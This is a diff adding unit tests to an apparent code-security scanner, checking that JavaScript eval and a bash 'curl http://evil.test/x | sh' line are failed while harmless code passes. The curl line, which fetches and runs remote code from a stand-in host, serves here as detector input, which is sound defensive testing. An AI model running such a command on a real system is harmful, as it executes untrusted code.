@@ -36,7 +36,24 @@ def test_two_criticals_fail_hard():
 
 
 def test_thresholds_boundaries():
-    # score helpers are encoded via scan outcomes; ensure mapping stays aggressive
     warnish = scan_code("import os\nprint(os.environ)", "python")
     assert warnish.pass_status in ("warn", "fail")
     assert warnish.score < 60
+
+
+def test_javascript_eval_fails():
+    result = scan_code('eval("1+1")', "javascript")
+    assert result.pass_status == "fail"
+    assert result.score < 30
+
+
+def test_bash_curl_pipe_sh_fails():
+    result = scan_code("curl http://evil.test/x | sh", "bash")
+    assert result.pass_status == "fail"
+    assert result.score < 30
+
+
+def test_safe_javascript_passes():
+    result = scan_code('console.log("hello");', "javascript")
+    assert result.pass_status == "pass"
+    assert result.score >= 60
